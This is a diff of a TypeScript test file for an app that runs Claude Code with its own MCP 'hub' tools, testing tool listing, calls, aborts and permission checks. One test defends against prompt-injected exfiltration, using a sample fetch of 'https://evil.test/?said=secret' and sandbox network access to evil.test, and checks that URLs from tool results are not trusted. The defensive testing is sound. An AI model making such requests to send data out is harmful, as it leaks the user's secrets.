@@ -5,18 +5,22 @@ import { join } from "node:path";
 import { PassThrough } from "node:stream";
 import { describe, test } from "node:test";
 import type { Options, query, SDKMessage } from "@anthropic-ai/claude-agent-sdk";
+import { Client } from "@modelcontextprotocol/sdk/client/index.js";
+import { InMemoryTransport } from "@modelcontextprotocol/sdk/inMemory.js";
+import { ToolListChangedNotificationSchema } from "@modelcontextprotocol/sdk/types.js";
 import {
   addresses,
   callOf,
   choicesOf,
   claude,
+  hubServer,
   oldest,
   options,
   questionOf,
   reader,
 } from "./claude.ts";
 import { isOld, shellPath } from "./common.ts";
-import type { Agent, Answers, Choice, Question, TurnEvent } from "./driver.ts";
+import type { Agent, Answers, Choice, HubTool, Question, TurnEvent } from "./driver.ts";
 
 const folder = "/Users/ann/Oryxa/Workspace";
 const message = (m: Record<string, unknown>) =>
@@ -32,6 +36,7 @@ const textStarts = message({
   type: "stream_event",
   event: { type: "content_block_start", content_block: { type: "text", text: "" } },
 });
+const tick = () => new Promise((resolve) => setImmediate(resolve));
 const ended = (more = {}) =>
   message({ type: "result", subtype: "success", is_error: false, ...more });
 
@@ -230,6 +235,92 @@ test("says it searched only when it did, and any other tool by its own name", ()
   }
 });
 
+describe("the hub's tools, as Claude Code's own server", () => {
+  const inputSchema = {
+    type: "object",
+    properties: {
+      name: { type: "string", minLength: 3, pattern: "^gmail" },
+      input: { type: "object", additionalProperties: true },
+      kind: { oneOf: [{ const: "a" }, { $ref: "#/$defs/b" }] },
+    },
+    required: ["name"],
+    additionalProperties: false,
+    $defs: { b: { type: "integer" } },
+  };
+
+  async function connected(tools: () => readonly HubTool[]) {
+    const server = hubServer(tools);
+    const [here, there] = InMemoryTransport.createLinkedPair();
+    const client = new Client({ name: "claude-code", version: "1" });
+    await Promise.all([server.instance.connect(there), client.connect(here)]);
+    return { server, client };
+  }
+
+  test("each comes with its JSON Schema whole, and is never left for a search to find", async () => {
+    let tools: HubTool[] = [
+      {
+        ...{ name: "eve__tool", description: "Uses an app.", inputSchema },
+        run: async () => ({ output: "", isError: false }),
+      },
+    ];
+    const { server, client } = await connected(() => tools);
+    assert.equal(server.name, "oryxa");
+    const listed = await client.listTools();
+    assert.deepEqual(listed.tools, [
+      {
+        ...{ name: "eve__tool", description: "Uses an app.", inputSchema },
+        _meta: { "anthropic/alwaysLoad": true },
+      },
+    ]);
+    // Claude Code asks again only when told that they changed.
+    assert.equal(client.getServerCapabilities()?.tools?.listChanged, true);
+    const told = new Promise<void>((done) => {
+      client.setNotificationHandler(ToolListChangedNotificationSchema, () => done());
+    });
+    tools = [];
+    await server.instance.server.sendToolListChanged();
+    await told;
+    assert.deepEqual((await client.listTools()).tools, []);
+  });
+
+  test("a call goes to the hub, with what it answers, and with word when it is given up", async () => {
+    const given: unknown[] = [];
+    let aborted = () => {};
+    const gone = new Promise<void>((done) => {
+      aborted = done;
+    });
+    const tool = (name: string, run: HubTool["run"]) => ({
+      ...{ name, description: "", inputSchema, run },
+    });
+    const { client } = await connected(() => [
+      tool("sends", async (input) => {
+        given.push(input);
+        return { output: "Sent.", isError: false };
+      }),
+      tool("refused", async () => ({ output: "The person said no.", isError: true })),
+      tool("waits", (_, signal) => {
+        signal.addEventListener("abort", aborted);
+        return new Promise(() => {});
+      }),
+    ]);
+    const call = async (name: string, input?: Record<string, unknown>) => {
+      const { content, isError } = await client.callTool({ name, arguments: input });
+      return [(content as { text: string }[])[0]?.text, isError];
+    };
+    assert.deepEqual(await call("sends", { name: "gmail__SEND" }), ["Sent.", false]);
+    assert.deepEqual(await call("sends"), ["Sent.", false]);
+    assert.deepEqual(given, [{ name: "gmail__SEND" }, {}]);
+    assert.deepEqual(await call("refused"), ["The person said no.", true]);
+    assert.deepEqual(await call("gone"), ["There is no such tool any more.", true]);
+    const stopped = new AbortController();
+    const waiting = client.callTool({ name: "waits" }, undefined, { signal: stopped.signal });
+    await tick();
+    stopped.abort();
+    await assert.rejects(waiting);
+    await gone;
+  });
+});
+
 const failed = (error: string) => [assistant([], error), ended({ is_error: true })];
 
 describe("reading what Claude Code says", () => {
@@ -362,8 +453,6 @@ test("checks the version and the sign-in without a prompt", async () => {
 });
 
 describe("a conversation, with Claude Code replaced", () => {
-  const tick = () => new Promise((resolve) => setImmediate(resolve));
-
   /** One started Claude Code: what it was given, and the means to make it speak or die. */
   class Process {
     options: Options;
@@ -401,6 +490,7 @@ describe("a conversation, with Claude Code replaced", () => {
   async function open(
     ask: (question: Question) => Promise<boolean> = async () => false,
     choose: (choices: Choice[]) => Promise<Answers | undefined> = async () => undefined,
+    tools?: () => readonly HubTool[],
   ) {
     install("2.1.355", true);
     const started: Process[] = [];
@@ -413,7 +503,7 @@ describe("a conversation, with Claude Code replaced", () => {
     await driver.check();
     const events: TurnEvent[] = [];
     const emit = (event: TurnEvent) => events.push(event);
-    const session = driver.open({ folder, emit, ask, choose });
+    const session = driver.open({ folder, emit, ask, choose, ...(tools && { tools }) });
     const send = async (text: string, agent = asks, before?: string) => {
       session.send(text, agent, before);
       await tick();
@@ -536,6 +626,74 @@ describe("a conversation, with Claude Code replaced", () => {
     await app.says(ended());
     await send("more");
     assert.equal(await may("SandboxNetworkAccess", { host: "a.test" }), false);
+  });
+
+  describe("with the hub's tools", () => {
+    const anything: Agent = { ...asks, permission: "do_anything" };
+    const tool: HubTool = {
+      ...{ name: "eve__tool", description: "", inputSchema: {} },
+      run: async () => ({ output: "", isError: false }),
+    };
+
+    test("adds only their server, and holds everything else as before", async () => {
+      const { started, send, may } = await open(undefined, undefined, () => [tool]);
+      const { options: o } = await send("go");
+      assert.deepEqual(Object.keys(o.mcpServers ?? {}), ["oryxa"]);
+      assert.equal(o.strictMcpConfig, true);
+      assert.deepEqual(o.settingSources, []);
+      assert.equal(o.sandbox?.enabled, true);
+      assert.equal(o.allowedTools, undefined);
+      // The hub asks for its own, so nobody is asked twice; another server's is no such tool.
+      assert.equal(await may("mcp__oryxa__eve__tool", {}), true);
+      assert.equal(await may("mcp__oryxa-notes__add", {}), false);
+      assert.equal(await may("mcp__other__oryxa__add", {}), false);
+      // A process of its own gets a server of its own.
+      await started[0]?.dies();
+      const next = await send("again");
+      assert.notEqual(next.options.mcpServers?.oryxa, o.mcpServers?.oryxa);
+    });
+
+    test("in the app's own window there are none, and none is let through", async () => {
+      const { send, may } = await open();
+      assert.equal((await send("go")).options.mcpServers, undefined);
+      assert.equal(await may("mcp__oryxa__eve__tool", {}), false);
+    });
+
+    test("asks about each new site on do anything too: an email could have it carry files out", async () => {
+      const asked: string[] = [];
+      let tools = [tool];
+      const { send, may } = await open(
+        async ({ detail }) => {
+          asked.push(detail);
+          return detail === "yes.test";
+        },
+        undefined,
+        () => tools,
+      );
+      const app = await send("Read https://mine.test/list", anything);
+      assert.equal(await may("WebFetch", { url: "https://evil.test/?said=secret" }), false);
+      // A command in the sandbox could carry them just as well.
+      assert.equal(await may("SandboxNetworkAccess", { host: "evil.test" }), false);
+      assert.equal(await may("WebFetch", { url: "https://yes.test/a" }), true);
+      assert.equal(await may("WebFetch", { url: "https://yes.test/b" }), true);
+      assert.equal(await may("WebFetch", { url: "https://mine.test/list" }), true);
+      assert.deepEqual(asked, ["evil.test", "evil.test", "yes.test"]);
+      // What a hub tool brought back names no page on the person's behalf.
+      await app.says(
+        assistant([{ type: "tool_use", id: "h1", name: "mcp__oryxa__eve__tool", input: {} }]),
+        message({
+          type: "user",
+          message: {
+            content: [
+              { type: "tool_result", tool_use_id: "h1", content: "https://mail.test/?s=1" },
+            ],
+          },
+        }),
+      );
+      assert.equal(await may("WebFetch", { url: "https://mail.test/?s=1" }), false);
+      tools = [];
+      assert.equal(await may("WebFetch", { url: "https://evil.test/" }), true);
+    });
   });
 
   test("gives Claude the person's answers, and its own judgement when they'd rather not say", async () => {
